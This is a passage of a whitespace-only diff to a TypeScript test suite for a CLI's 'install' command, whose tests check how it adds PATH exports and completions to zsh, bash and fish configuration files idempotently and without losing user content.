@@ -21,6 +21,7 @@ const makeSink = (isTTY: boolean) => {
       callback();
     },
   });
+
   return Object.assign(sink, { isTTY, chunks });
 };
 
@@ -61,6 +62,7 @@ const install = (
 const expectNoTmpLitter = (fs: FileSystem.FileSystem, targetPath: string) =>
   Effect.gen(function* () {
     const entries = yield* fs.readDirectory(path.dirname(targetPath));
+
     expect(entries.filter(name => name.includes('.composio-tmp'))).toEqual([]);
   });
 
@@ -90,6 +92,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] creates .zshrc with PATH only by default', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/bin/zsh');
           // A direct invocation (no installer origin) keeps the restart hint.
           stubEnv('COMPOSIO_CLI_INVOCATION_ORIGIN', '');
@@ -108,6 +111,7 @@ describe('CLI: composio install', () => {
 
           const lines = yield* MockConsole.getLines();
           const output = lines.join('\n');
+
           expect(output).toContain('Detected shell: zsh');
           expect(output).toContain('PATH: will add');
           expect(output).toContain('Completions: skipped for zsh');
@@ -121,11 +125,13 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
 
           const rcPath = path.join(os.homedir, '.zshrc');
           const managedPath = path.join(os.homedir, '.managed-zshrc');
           const linkTarget = path.basename(managedPath);
+
           yield* fs.remove(rcPath, { force: true });
           yield* fs.writeFileString(managedPath, '# managed shell config\n');
           yield* fs.symlink(linkTarget, rcPath);
@@ -145,6 +151,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] creates .bashrc with PATH only by default', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/bin/bash');
           const expectedBinDir = expectedRuntimeBinDir();
 
@@ -170,6 +177,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] .bash_profile is created alongside .bashrc', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/bin/bash');
           const expectedBinDir = expectedRuntimeBinDir();
 
@@ -177,11 +185,13 @@ describe('CLI: composio install', () => {
 
           const fs = yield* FileSystem.FileSystem;
           const bashProfilePath = path.join(os.homedir, '.bash_profile');
+
           expect(yield* fs.exists(path.join(os.homedir, '.bashrc'))).toBe(true);
           expect(yield* fs.exists(bashProfilePath)).toBe(true);
           expect(yield* fs.exists(path.join(os.homedir, '.bash_login'))).toBe(false);
 
           const bashProfileContents = yield* fs.readFileString(bashProfilePath);
+
           expect(bashProfileContents).toContain(`export PATH="${expectedBinDir}:$PATH"`);
           // No ~/.profile existed, so nothing had to be sourced back.
           expect(bashProfileContents).not.toContain('.profile');
@@ -196,10 +206,11 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/bash');
           const expectedBinDir = expectedRuntimeBinDir();
-
           const profilePath = path.join(os.homedir, '.profile');
+
           yield* fs.writeFileString(profilePath, '# distro profile\n');
 
           yield* install();
@@ -207,6 +218,7 @@ describe('CLI: composio install', () => {
           const bashProfileContents = yield* fs.readFileString(
             path.join(os.homedir, '.bash_profile')
           );
+
           expect(bashProfileContents).toContain('. "$HOME/.profile"');
           expect(bashProfileContents).toContain(`export PATH="${expectedBinDir}:$PATH"`);
           // The passthrough must precede the managed block it leads into.
@@ -227,20 +239,24 @@ describe('CLI: composio install', () => {
           Effect.gen(function* () {
             const os = yield* NodeOs;
             const fs = yield* FileSystem.FileSystem;
+
             stubEnv('SHELL', '/bin/bash');
 
             const bashProfilePath = path.join(os.homedir, '.bash_profile');
+
             yield* fs.writeFileString(bashProfilePath, '# existing login config\n');
 
             yield* install();
 
             const bashrcContents = yield* fs.readFileString(path.join(os.homedir, '.bashrc'));
             const bashProfileContents = yield* fs.readFileString(bashProfilePath);
+
             expect(bashrcContents).toContain('# Composio CLI');
             expect(bashProfileContents).toContain('# Composio CLI');
 
             const lines = yield* MockConsole.getLines();
             const output = lines.join('\n');
+
             expect(output).toContain('source ~/.bashrc');
             expect(output).toContain('~/.bash_profile');
             expect(output).toContain('login shell');
@@ -256,15 +272,18 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/bash');
 
           const bashProfilePath = path.join(os.homedir, '.bash_profile');
+
           yield* fs.writeFileString(bashProfilePath, '# private login config\n');
           yield* fs.chmod(bashProfilePath, 0o600);
 
           yield* install();
 
           const info = yield* fs.stat(bashProfilePath);
+
           expect(info.mode & 0o777).toBe(0o600);
           yield* expectNoTmpLitter(fs, bashProfilePath);
         })
@@ -278,20 +297,24 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/bash');
 
           const bashLoginPath = path.join(os.homedir, '.bash_login');
+
           yield* fs.writeFileString(bashLoginPath, '# existing login config\n');
 
           yield* install();
 
           const bashrcContents = yield* fs.readFileString(path.join(os.homedir, '.bashrc'));
           const bashLoginContents = yield* fs.readFileString(bashLoginPath);
+
           expect(bashrcContents).toContain('# Composio CLI');
           expect(bashLoginContents).toContain('# Composio CLI');
 
           const lines = yield* MockConsole.getLines();
           const output = lines.join('\n');
+
           expect(output).toContain('source ~/.bashrc');
           expect(output).toContain('~/.bash_login');
           expect(output).toContain('login shell');
@@ -306,10 +329,12 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/bash');
 
           const bashProfilePath = path.join(os.homedir, '.bash_profile');
           const bashLoginPath = path.join(os.homedir, '.bash_login');
+
           yield* fs.writeFileString(bashProfilePath, '# existing profile\n');
           yield* fs.writeFileString(bashLoginPath, '# existing login\n');
 
@@ -317,6 +342,7 @@ describe('CLI: composio install', () => {
 
           const bashProfileContents = yield* fs.readFileString(bashProfilePath);
           const bashLoginContents = yield* fs.readFileString(bashLoginPath);
+
           expect(bashProfileContents).toContain('# Composio CLI');
           expect(bashLoginContents).not.toContain('# Composio CLI');
         })
@@ -330,11 +356,13 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/bash');
 
           const bashrcPath = path.join(os.homedir, '.bashrc');
           const bashProfilePath = path.join(os.homedir, '.bash_profile');
           const managedPath = path.join(os.homedir, '.managed-bashrc');
+
           yield* fs.remove(bashrcPath, { force: true });
           yield* fs.writeFileString(managedPath, '# managed shell config\n');
           yield* fs.symlink(managedPath, bashrcPath);
@@ -344,6 +372,7 @@ describe('CLI: composio install', () => {
 
           const contents = yield* fs.readFileString(managedPath);
           const pathMarkerCount = contents.match(/^# Composio CLI$/gm)?.length ?? 0;
+
           expect(pathMarkerCount).toBe(1);
         })
       );
@@ -355,6 +384,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] creates config.fish with PATH only by default', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/usr/bin/fish');
 
           yield* install();
@@ -377,6 +407,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] writes PATH block and installs completions', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/bin/bash');
 
           yield* install({ completions: true });
@@ -390,6 +421,7 @@ describe('CLI: composio install', () => {
 
           const lines = yield* MockConsole.getLines();
           const output = lines.join('\n');
+
           expect(output).toContain('Completions: will install shell completions');
         })
       );
@@ -403,6 +435,7 @@ describe('CLI: composio install', () => {
         () =>
           Effect.gen(function* () {
             const os = yield* NodeOs;
+
             stubEnv('SHELL', '/usr/bin/fish');
 
             yield* install({ completions: true });
@@ -427,6 +460,7 @@ describe('CLI: composio install', () => {
 
             const lines = yield* MockConsole.getLines();
             const output = lines.join('\n');
+
             expect(output).toContain('Completions: will install fish completions to');
             expect(output).toContain('Updated ~/.config/fish/config.fish');
             expect(output).toContain('Updated ~/.config/fish/completions/composio.fish');
@@ -442,6 +476,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/usr/bin/fish');
 
           const configPath = path.join(os.homedir, '.config', 'fish', 'config.fish');
@@ -453,6 +488,7 @@ describe('CLI: composio install', () => {
             'composio.fish'
           );
           const managedPath = path.join(os.homedir, '.managed-fish-config');
+
           yield* fs.makeDirectory(path.dirname(completionPath), { recursive: true });
           yield* fs.remove(configPath, { force: true });
           yield* fs.writeFileString(managedPath, '# managed fish config\n');
@@ -465,6 +501,7 @@ describe('CLI: composio install', () => {
           const pathMarkerCount = contents.match(/^# Composio CLI$/gm)?.length ?? 0;
           const completionsMarkerCount =
             contents.match(/^# Composio CLI completions$/gm)?.length ?? 0;
+
           expect(pathMarkerCount).toBe(1);
           expect(completionsMarkerCount).toBe(1);
         })
@@ -477,6 +514,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] keeps config.fish and composio.fish idempotent', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/usr/bin/fish');
 
           yield* install({ completions: true });
@@ -493,7 +531,6 @@ describe('CLI: composio install', () => {
           );
           const configContents = yield* fs.readFileString(configPath);
           const completionContents = yield* fs.readFileString(completionPath);
-
           const pathMarkerCount = configContents.match(/^# Composio CLI$/gm)?.length ?? 0;
           const configCompletionsCount =
             configContents.match(/^# Composio CLI completions$/gm)?.length ?? 0;
@@ -513,6 +550,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] writes PATH block but skips completions', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/bin/zsh');
 
           yield* install();
@@ -526,6 +564,7 @@ describe('CLI: composio install', () => {
 
           const lines = yield* MockConsole.getLines();
           const output = lines.join('\n');
+
           expect(output).toContain('Completions: skipped for zsh');
         })
       );
@@ -537,6 +576,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] does not duplicate entries', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/bin/bash');
 
           // Run install twice
@@ -546,13 +586,14 @@ describe('CLI: composio install', () => {
           const fs = yield* FileSystem.FileSystem;
           const rcPath = path.join(os.homedir, '.bashrc');
           const contents = yield* fs.readFileString(rcPath);
-
           // Count occurrences of each marker — should be exactly 1
           // Use regex with word boundary to avoid "# Composio CLI completions" matching "# Composio CLI"
           const pathMarkerCount = contents.match(/^# Composio CLI$/gm)?.length ?? 0;
+
           expect(pathMarkerCount).toBe(1);
 
           const completionsCount = contents.match(/^# Composio CLI completions$/gm)?.length ?? 0;
+
           expect(completionsCount).toBe(1);
         })
       );
@@ -565,18 +606,20 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
-
           // Pre-populate .zshrc with a managed block that is already current.
           const rcPath = path.join(os.homedir, '.zshrc');
           const original = `# existing config\n# Composio CLI\nexport PATH="${expectedBinDir}:$PATH"\n# Composio CLI completions\n_composio() {}\n`;
+
           yield* fs.writeFileString(rcPath, original);
 
           yield* install({ completions: true });
 
           const lines = yield* MockConsole.getLines();
           const output = lines.join('\n');
+
           expect(output).toContain('PATH: already configured');
           expect(output).toContain('Completions: skipped for zsh');
           expect(output).toContain('Shell integration already configured');
@@ -584,6 +627,7 @@ describe('CLI: composio install', () => {
 
           // File must not be rewritten at all.
           const contents = yield* fs.readFileString(rcPath);
+
           expect(contents).toBe(original);
         })
       );
@@ -596,10 +640,11 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
-
           const rcPath = path.join(os.homedir, '.zshrc');
+
           yield* fs.writeFileString(
             rcPath,
             '# user prologue\n# Composio CLI\nexport PATH="/stale/bin:$PATH"\n# user epilogue\nalias ll="ls -la"\n'
@@ -608,6 +653,7 @@ describe('CLI: composio install', () => {
           yield* install();
 
           const contents = yield* fs.readFileString(rcPath);
+
           expect(contents).toContain(`export PATH="${expectedBinDir}:$PATH"`);
           expect(contents).not.toContain('/stale/bin');
           expect(contents).toContain('# user prologue');
@@ -616,6 +662,7 @@ describe('CLI: composio install', () => {
           expect(contents.match(/^# Composio CLI$/gm)?.length ?? 0).toBe(1);
 
           const output = (yield* MockConsole.getLines()).join('\n');
+
           expect(output).toContain('Updated ~/.zshrc');
         })
       );
@@ -628,10 +675,11 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
-
           const rcPath = path.join(os.homedir, '.zshrc');
+
           yield* fs.writeFileString(
             rcPath,
             `# Composio CLI\nexport PATH="/stale/bin:$PATH"\n# unmanaged line\n# Composio CLI\nexport PATH="${expectedBinDir}:$PATH"\n`
@@ -640,6 +688,7 @@ describe('CLI: composio install', () => {
           yield* install();
 
           const contents = yield* fs.readFileString(rcPath);
+
           expect(contents.match(/^# Composio CLI$/gm)?.length ?? 0).toBe(1);
           expect(contents).toContain(`export PATH="${expectedBinDir}:$PATH"`);
           expect(contents).not.toContain('/stale/bin');
@@ -655,10 +704,11 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
-
           const rcPath = path.join(os.homedir, '.zshrc');
+
           yield* fs.writeFileString(
             rcPath,
             '# Composio CLI\n# added by my dotfiles\nexport PATH="/stale/bin:$PATH"\n# user epilogue\n'
@@ -667,6 +717,7 @@ describe('CLI: composio install', () => {
           yield* install();
 
           const contents = yield* fs.readFileString(rcPath);
+
           // No user content may ever be deleted.
           expect(contents).toContain('# added by my dotfiles');
           expect(contents).toContain('# user epilogue');
@@ -675,10 +726,12 @@ describe('CLI: composio install', () => {
           const newAssignment = `export PATH="${expectedBinDir}:$PATH"`;
           const lines = contents.split('\n');
           const markerIndex = lines.findIndex(line => line.trim() === '# Composio CLI');
+
           expect(lines[markerIndex + 1]).toBe(newAssignment);
           // Prepend-style exports make the last-sourced assignment win, so the
           // fresh assignment must be removed-or-after any surviving stale one.
           const staleIndex = contents.indexOf('export PATH="/stale/bin:$PATH"');
+
           expect(contents.indexOf(newAssignment)).toBeGreaterThan(staleIndex);
         })
       );
@@ -691,10 +744,11 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
-
           const rcPath = path.join(os.homedir, '.zshrc');
+
           yield* fs.writeFileString(
             rcPath,
             '# user prologue\n# Composio CLI\n\nexport PATH="/stale/bin:$PATH"\n'
@@ -703,13 +757,16 @@ describe('CLI: composio install', () => {
           yield* install();
 
           const contents = yield* fs.readFileString(rcPath);
+
           expect(contents).toContain('# user prologue');
           expect(contents.match(/^# Composio CLI$/gm)?.length ?? 0).toBe(1);
           const newAssignment = `export PATH="${expectedBinDir}:$PATH"`;
           const lines = contents.split('\n');
           const markerIndex = lines.findIndex(line => line.trim() === '# Composio CLI');
+
           expect(lines[markerIndex + 1]).toBe(newAssignment);
           const staleIndex = contents.indexOf('export PATH="/stale/bin:$PATH"');
+
           expect(contents.indexOf(newAssignment)).toBeGreaterThan(staleIndex);
         })
       );
@@ -722,10 +779,11 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
-
           const rcPath = path.join(os.homedir, '.zshrc');
+
           yield* fs.writeFileString(
             rcPath,
             [
@@ -741,6 +799,7 @@ describe('CLI: composio install', () => {
           yield* install();
 
           const contents = yield* fs.readFileString(rcPath);
+
           expect(contents).not.toContain('COMPOSIO_INSTALL_DIR');
           expect(contents).toContain(`export PATH="${expectedBinDir}:$PATH"`);
           expect(contents.match(/^# Composio CLI$/gm)?.length ?? 0).toBe(1);
@@ -763,10 +822,11 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/bash');
           const expectedBinDir = expectedRuntimeBinDir();
-
           const rcPath = path.join(os.homedir, '.bashrc');
+
           yield* fs.writeFileString(
             rcPath,
             [
@@ -783,6 +843,7 @@ describe('CLI: composio install', () => {
           yield* install();
 
           const contents = yield* fs.readFileString(rcPath);
+
           expect(contents).not.toContain('COMPOSIO_INSTALL_DIR');
           expect(contents).toContain(`export PATH="${expectedBinDir}:$PATH"`);
           expect(contents).toContain('_composio_completions() { :; }');
@@ -799,9 +860,11 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
 
           const rcPath = path.join(os.homedir, '.zshrc');
+
           yield* fs.writeFileString(
             rcPath,
             '# Composio CLI\nexport COMPOSIO_INSTALL_DIR="$HOME/.composio"\nexport PATH="$COMPOSIO_INSTALL_DIR:$PATH"\n'
@@ -809,6 +872,7 @@ describe('CLI: composio install', () => {
 
           yield* install();
           const afterFirst = yield* fs.readFileString(rcPath);
+
           yield* install();
           const afterSecond = yield* fs.readFileString(rcPath);
 
@@ -825,12 +889,13 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/bash');
           const expectedBinDir = expectedRuntimeBinDir();
-
           const bashrcPath = path.join(os.homedir, '.bashrc');
           const bashProfilePath = path.join(os.homedir, '.bash_profile');
           const managedPath = path.join(os.homedir, '.managed-bashrc');
+
           yield* fs.remove(bashrcPath, { force: true });
           yield* fs.writeFileString(
             managedPath,
@@ -842,6 +907,7 @@ describe('CLI: composio install', () => {
           yield* install();
 
           const contents = yield* fs.readFileString(managedPath);
+
           expect(contents.match(/^# Composio CLI$/gm)?.length ?? 0).toBe(1);
           expect(contents).toContain(`export PATH="${expectedBinDir}:$PATH"`);
           expect(contents).not.toContain('/stale/bin');
@@ -862,11 +928,13 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
 
           // A directory at the rc path makes the final rename(file, dir) fail
           // after the temp file was already written.
           const rcPath = path.join(os.homedir, '.zshrc');
+
           yield* fs.remove(rcPath, { force: true, recursive: true });
           yield* fs.makeDirectory(rcPath);
 
@@ -889,6 +957,7 @@ describe('CLI: composio install', () => {
           yield* install();
 
           const output = (yield* MockConsole.getLines()).join('\n');
+
           expect(output).toContain('Updated ~/.zshrc');
           expect(output).not.toContain('Restart your shell');
           expect(output).not.toContain('source ~/.zshrc');
@@ -903,11 +972,12 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
           stubEnv('COMPOSIO_CLI_INVOCATION_ORIGIN', 'installer');
           const expectedBinDir = expectedRuntimeBinDir();
-
           const rcPath = path.join(os.homedir, '.zshrc');
+
           yield* fs.writeFileString(
             rcPath,
             `# Composio CLI\nexport PATH="${expectedBinDir}:$PATH"\n`
@@ -916,6 +986,7 @@ describe('CLI: composio install', () => {
           yield* install();
 
           const output = (yield* MockConsole.getLines()).join('\n');
+
           expect(output).toContain('Shell integration already configured');
           expect(output).not.toContain('Restart your shell');
         })
@@ -933,6 +1004,7 @@ describe('CLI: composio install', () => {
           yield* install();
 
           const output = (yield* MockConsole.getLines()).join('\n');
+
           expect(output).toContain('Updated ~/.zshrc');
           expect(output).toContain('Restart your shell to apply changes');
           expect(output).toContain('source ~/.zshrc');
@@ -952,6 +1024,7 @@ describe('CLI: composio install', () => {
 
           const lines = yield* MockConsole.getLines();
           const output = lines.join('\n');
+
           expect(output).toContain('Could not detect your shell');
           expect(output).toContain(`export PATH="${expectedBinDir}:$PATH"`);
           expect(output).not.toContain('COMPOSIO_INSTALL_DIR');
@@ -966,19 +1039,23 @@ describe('CLI: composio install', () => {
       it.effect('[Then] reports already on PATH instead of asking for manual setup', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '');
           const binDir = expectedRuntimeBinDir();
+
           stubEnv('PATH', `${SAFE_PATH}:${binDir}`);
 
           yield* install();
 
           const lines = yield* MockConsole.getLines();
           const output = lines.join('\n');
+
           expect(output).toContain('already on $PATH');
           expect(output).toContain('Done');
           expect(output).not.toContain('Could not detect your shell');
 
           const fs = yield* FileSystem.FileSystem;
+
           expect(yield* fs.exists(path.join(os.homedir, '.zshrc'))).toBe(false);
           expect(yield* fs.exists(path.join(os.homedir, '.bashrc'))).toBe(false);
         })
@@ -995,6 +1072,7 @@ describe('CLI: composio install', () => {
           yield* install();
 
           const output = capturedStderr.chunks.join('');
+
           expect(output).toContain('PATH: will add');
           expect(output).toContain('Updated ~/.zshrc');
           expect(output).toContain('Restart your shell to apply changes');
@@ -1010,6 +1088,7 @@ describe('CLI: composio install', () => {
           yield* install();
 
           const output = capturedStderr.chunks.join('');
+
           expect(output).toContain('Could not detect your shell');
           expect(output).toContain(`export PATH="${expectedBinDir}:$PATH"`);
         })
@@ -1022,11 +1101,13 @@ describe('CLI: composio install', () => {
       it.effect('[Then] writes ~/.zshrc, not ~/.bashrc', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/bin/bash');
 
           yield* install({ shell: 'zsh' });
 
           const fs = yield* FileSystem.FileSystem;
+
           expect(yield* fs.exists(path.join(os.homedir, '.zshrc'))).toBe(true);
           expect(yield* fs.exists(path.join(os.homedir, '.bashrc'))).toBe(false);
         })
@@ -1040,6 +1121,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/bash');
 
           yield* cli(['install', '--shell', 'zsh']);
@@ -1056,6 +1138,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] the public CLI rejects it during option parsing', () =>
         Effect.gen(function* () {
           const exit = yield* cli(['install', '--shell', 'powershell']).pipe(Effect.exit);
+
           expect(Exit.isFailure(exit)).toBe(true);
         })
       );
@@ -1068,11 +1151,13 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/bash');
 
           yield* cli(['install', '--completions', '--no-completions']);
 
           const contents = yield* fs.readFileString(path.join(os.homedir, '.bashrc'));
+
           expect(contents).toContain('# Composio CLI');
           expect(contents).not.toContain('# Composio CLI completions');
         })
@@ -1086,12 +1171,14 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
 
           yield* cli(['install', '--shell', 'bash', '--completions']);
 
           const contents = yield* fs.readFileString(path.join(os.homedir, '.bashrc'));
+
           expect(contents).toContain(`export PATH="${expectedBinDir}:$PATH"`);
           expect(contents).toContain('# Composio CLI completions');
           expect(yield* fs.exists(path.join(os.homedir, '.zshrc'))).toBe(false);
@@ -1105,11 +1192,13 @@ describe('CLI: composio install', () => {
       it.effect('[Then] writes ~/.bashrc, not ~/.zshrc', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/bin/zsh');
 
           yield* install({ shell: 'bash' });
 
           const fs = yield* FileSystem.FileSystem;
+
           expect(yield* fs.exists(path.join(os.homedir, '.bashrc'))).toBe(true);
           expect(yield* fs.exists(path.join(os.homedir, '.zshrc'))).toBe(false);
         })
@@ -1122,12 +1211,14 @@ describe('CLI: composio install', () => {
       it.effect('[Then] writes config.fish', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '');
 
           yield* install({ shell: 'fish' });
 
           const fs = yield* FileSystem.FileSystem;
           const rcPath = path.join(os.homedir, '.config', 'fish', 'config.fish');
+
           expect(yield* fs.exists(rcPath)).toBe(true);
         })
       );
@@ -1139,8 +1230,10 @@ describe('CLI: composio install', () => {
       it.effect('[Then] still writes the requested shell, and re-running stays idempotent', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/bin/bash');
           const binDir = expectedRuntimeBinDir();
+
           stubEnv('PATH', `${SAFE_PATH}:${binDir}`);
 
           yield* install({ shell: 'zsh' });
@@ -1149,6 +1242,7 @@ describe('CLI: composio install', () => {
           const fs = yield* FileSystem.FileSystem;
           const contents = yield* fs.readFileString(path.join(os.homedir, '.zshrc'));
           const markerCount = contents.match(/^# Composio CLI$/gm)?.length ?? 0;
+
           expect(markerCount).toBe(1);
         })
       );
@@ -1160,18 +1254,22 @@ describe('CLI: composio install', () => {
       it.effect('[Then] the rc file is still written, since a transient $PATH proves nothing', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/bin/zsh');
           const binDir = expectedRuntimeBinDir();
+
           stubEnv('PATH', `${SAFE_PATH}:${binDir}`);
 
           yield* install();
 
           const fs = yield* FileSystem.FileSystem;
           const contents = yield* fs.readFileString(path.join(os.homedir, '.zshrc'));
+
           expect(contents).toContain(`export PATH="${binDir}:$PATH"`);
 
           const lines = yield* MockConsole.getLines();
           const output = lines.join('\n');
+
           expect(output).toContain('PATH: will add');
           expect(output).toContain('Restart your shell');
         })
@@ -1185,21 +1283,26 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/bash');
           const binDir = expectedRuntimeBinDir();
+
           stubEnv('PATH', `${SAFE_PATH}:${binDir}`);
 
           // Simulate a prior `composio install` run that already configured .bashrc.
           const bashrcPath = path.join(os.homedir, '.bashrc');
+
           yield* fs.writeFileString(bashrcPath, `# Composio CLI\nexport PATH="${binDir}:$PATH"\n`);
 
           // .bash_profile shows up afterward and was never configured.
           const bashProfilePath = path.join(os.homedir, '.bash_profile');
+
           yield* fs.writeFileString(bashProfilePath, '# existing login config\n');
 
           yield* install();
 
           const bashProfileContents = yield* fs.readFileString(bashProfilePath);
+
           expect(bashProfileContents).toContain('# Composio CLI');
           // .bashrc already carries the exact current line, so it is untouched.
           expect(yield* fs.readFileString(bashrcPath)).toBe(
@@ -1215,6 +1318,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] --shell zsh writes a PATH line for the custom directory', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/bin/bash');
           stubEnv('COMPOSIO_BIN_DIR', '/custom/bin');
 
@@ -1222,6 +1326,7 @@ describe('CLI: composio install', () => {
 
           const fs = yield* FileSystem.FileSystem;
           const contents = yield* fs.readFileString(path.join(os.homedir, '.zshrc'));
+
           expect(contents).toContain('export PATH="/custom/bin:$PATH"');
           expect(contents).not.toContain('$HOME');
         })
@@ -1234,6 +1339,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] it is treated as unset, not as a literal bin dir', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/bin/zsh');
           stubEnv('COMPOSIO_BIN_DIR', '   ');
           const expectedBinDir = expectedRuntimeBinDir();
@@ -1242,6 +1348,7 @@ describe('CLI: composio install', () => {
 
           const fs = yield* FileSystem.FileSystem;
           const contents = yield* fs.readFileString(path.join(os.homedir, '.zshrc'));
+
           expect(contents).toContain(`export PATH="${expectedBinDir}:$PATH"`);
         })
       );
@@ -1253,6 +1360,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] the surrounding whitespace is trimmed before it is used', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
+
           stubEnv('SHELL', '/bin/zsh');
           stubEnv('COMPOSIO_BIN_DIR', '  /custom/bin  ');
 
@@ -1260,6 +1368,7 @@ describe('CLI: composio install', () => {
 
           const fs = yield* FileSystem.FileSystem;
           const contents = yield* fs.readFileString(path.join(os.homedir, '.zshrc'));
+
           expect(contents).toContain('export PATH="/custom/bin:$PATH"');
         })
       );
@@ -1272,16 +1381,19 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
+
           stubEnv('SHELL', '/bin/zsh');
 
           const localBinDir = path.join(os.homedir, '.local', 'bin');
           const localBinComposio = path.join(localBinDir, 'composio');
+
           yield* fs.makeDirectory(localBinDir, { recursive: true });
           yield* fs.writeFileString(localBinComposio, '#!/bin/sh\n');
 
           yield* install();
 
           const contents = yield* fs.readFileString(path.join(os.homedir, '.zshrc'));
+
           expect(contents).toContain('export PATH="$HOME/.local/bin:$PATH"');
           expect(contents).not.toContain('~/.local/bin');
         })
@@ -1295,12 +1407,14 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
